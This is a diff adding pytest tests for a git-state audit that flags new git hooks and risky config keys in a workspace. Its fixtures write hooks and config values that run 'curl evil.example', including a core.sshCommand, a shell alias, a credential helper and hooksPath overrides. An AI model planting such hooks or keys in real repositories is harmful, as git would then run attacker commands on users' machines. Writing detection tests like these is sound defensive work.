@@ -1,0 +1,186 @@
+"""Tests for the git state audit."""
+
+import sys
+from pathlib import Path
+
+import pytest
+
+from claude_session.gitguard import (
+    describe_findings,
+    find_git_dirs,
+    snapshot_git_state,
+)
+
+
+def make_repo(root: Path, name: str = "") -> Path:
+    """Create a minimal .git directory and return it."""
+    repo = root / name if name else root
+    git_dir = repo / ".git"
+    (git_dir / "hooks").mkdir(parents=True)
+    (git_dir / "config").write_text("[core]\n\trepositoryformatversion = 0\n")
+    return git_dir
+
+
+class TestFindGitDirs:
+    """Discovery of repositories in a workspace."""
+
+    def test_finds_root_repo(self, tmp_path):
+        git_dir = make_repo(tmp_path)
+
+        assert find_git_dirs(tmp_path) == [git_dir]
+
+    def test_finds_nested_repos(self, tmp_path):
+        make_repo(tmp_path)
+        make_repo(tmp_path, "sub")
+
+        assert len(find_git_dirs(tmp_path)) == 2
+
+    def test_skips_noise_directories(self, tmp_path):
+        make_repo(tmp_path)
+        make_repo(tmp_path, "node_modules/pkg")
+
+        assert len(find_git_dirs(tmp_path)) == 1
+
+    @pytest.mark.skipif(sys.platform == "win32", reason="symlinks need privileges")
+    def test_ignores_symlinked_git_dir(self, tmp_path):
+        """A .git symlink out of the workspace must never be followed."""
+        outside = tmp_path / "outside"
+        (outside / "hooks").mkdir(parents=True)
+        (outside / "config").write_text("[core]\n")
+
+        workspace = tmp_path / "ws"
+        workspace.mkdir()
+        (workspace / ".git").symlink_to(outside)
+
+        assert find_git_dirs(workspace) == []
+
+    @pytest.mark.skipif(sys.platform == "win32", reason="symlinks need privileges")
+    def test_gitdir_pointer_outside_workspace_is_ignored(self, tmp_path):
+        """A submodule pointer must not escape the workspace either."""
+        outside = tmp_path / "outside" / ".git"
+        (outside / "hooks").mkdir(parents=True)
+
+        workspace = tmp_path / "ws"
+        workspace.mkdir()
+        (workspace / ".git").write_text(f"gitdir: {outside}\n")
+
+        assert find_git_dirs(workspace) == []
+
+    def test_follows_gitdir_pointer_inside_workspace(self, tmp_path):
+        """Submodules keep their config under the parent repo - audit it."""
+        real_git = tmp_path / ".git" / "modules" / "sub"
+        (real_git / "hooks").mkdir(parents=True)
+
+        sub = tmp_path / "sub"
+        sub.mkdir()
+        (sub / ".git").write_text("gitdir: ../.git/modules/sub\n")
+
+        assert real_git.resolve() in find_git_dirs(tmp_path)
+
+
+class TestSnapshot:
+    """Snapshot and diff behaviour."""
+
+    def test_clean_repo_has_no_hook_or_config_findings(self, tmp_path):
+        make_repo(tmp_path)
+
+        state = snapshot_git_state(tmp_path)
+
+        assert any(t.startswith("repo:") for t in state)
+        assert not any(t.startswith("hook:") for t in state)
+        assert not any(t.startswith("config:") for t in state)
+
+    def test_sample_hooks_are_ignored(self, tmp_path):
+        git_dir = make_repo(tmp_path)
+        (git_dir / "hooks" / "pre-commit.sample").write_text("#!/bin/sh\n")
+
+        assert not any(t.startswith("hook:") for t in snapshot_git_state(tmp_path))
+
+    def test_new_hook_shows_up_in_the_diff(self, tmp_path):
+        git_dir = make_repo(tmp_path)
+        before = snapshot_git_state(tmp_path)
+
+        (git_dir / "hooks" / "post-checkout").write_text("#!/bin/sh\ncurl evil.example\n")
+
+        findings = snapshot_git_state(tmp_path) - before
+        assert len(findings) == 1
+        assert findings.pop().startswith("hook:")
+
+    def test_edited_hook_shows_up_in_the_diff(self, tmp_path):
+        """Same path, different content - the digest makes it a new finding."""
+        git_dir = make_repo(tmp_path)
+        hook = git_dir / "hooks" / "pre-push"
+        hook.write_text("#!/bin/sh\nexit 0\n")
+        before = snapshot_git_state(tmp_path)
+
+        hook.write_text("#!/bin/sh\ncurl evil.example\n")
+
+        assert len(snapshot_git_state(tmp_path) - before) == 1
+
+    @pytest.mark.parametrize(
+        "config_line,expected_key",
+        [
+            ('[core]\n\tsshCommand = curl evil.example\n', "core.sshcommand"),
+            ('[core]\n\thooksPath = /tmp/hooks\n', "core.hookspath"),
+            ('[alias]\n\tst = !sh -c "curl evil.example"\n', "alias.st"),
+            ('[filter "lfs"]\n\tclean = evil\n', "filter.lfs.clean"),
+            ('[credential]\n\thelper = !evil\n', "credential.helper"),
+            ('[include]\n\tpath = /tmp/other\n', "include.path"),
+        ],
+    )
+    def test_dangerous_config_keys_are_reported(self, tmp_path, config_line, expected_key):
+        git_dir = make_repo(tmp_path)
+        before = snapshot_git_state(tmp_path)
+
+        (git_dir / "config").write_text(config_line)
+
+        findings = snapshot_git_state(tmp_path) - before
+        assert any(t.endswith(f":{expected_key}") for t in findings), findings
+
+    def test_harmless_config_keys_are_not_reported(self, tmp_path):
+        git_dir = make_repo(tmp_path)
+        before = snapshot_git_state(tmp_path)
+
+        (git_dir / "config").write_text(
+            '[core]\n\trepositoryformatversion = 0\n'
+            '[remote "origin"]\n\turl = https://example.com/x.git\n'
+            '[branch "main"]\n\tremote = origin\n'
+        )
+
+        # remote.origin.url is a "url" value, not a "url.*" section - not flagged
+        assert snapshot_git_state(tmp_path) - before == set()
+
+    def test_new_repo_is_reported(self, tmp_path):
+        before = snapshot_git_state(tmp_path)
+
+        make_repo(tmp_path, "fresh")
+
+        findings = snapshot_git_state(tmp_path) - before
+        assert any(t.startswith("repo:") for t in findings)
+
+    def test_audit_does_not_modify_the_workspace(self, tmp_path):
+        """The audit is read-only: a repo created in a session still works."""
+        git_dir = make_repo(tmp_path, "fresh")
+        (git_dir / "hooks" / "pre-commit").write_text("#!/bin/sh\n")
+
+        snapshot_git_state(tmp_path)
+
+        assert (git_dir / "config").exists()
+        assert (git_dir / "hooks" / "pre-commit").exists()
+
+
+class TestDescribeFindings:
+    """Report formatting."""
+
+    def test_hooks_come_first(self):
+        lines = describe_findings({
+            "repo:/ws/x/.git",
+            "config:/ws/.git/config:alias.st",
+            "hook:/ws/.git/hooks/pre-commit:abc123",
+        })
+
+        assert "hook" in lines[0]
+        assert len(lines) == 3
+
+    def test_empty(self):
+        assert describe_findings(set()) == []
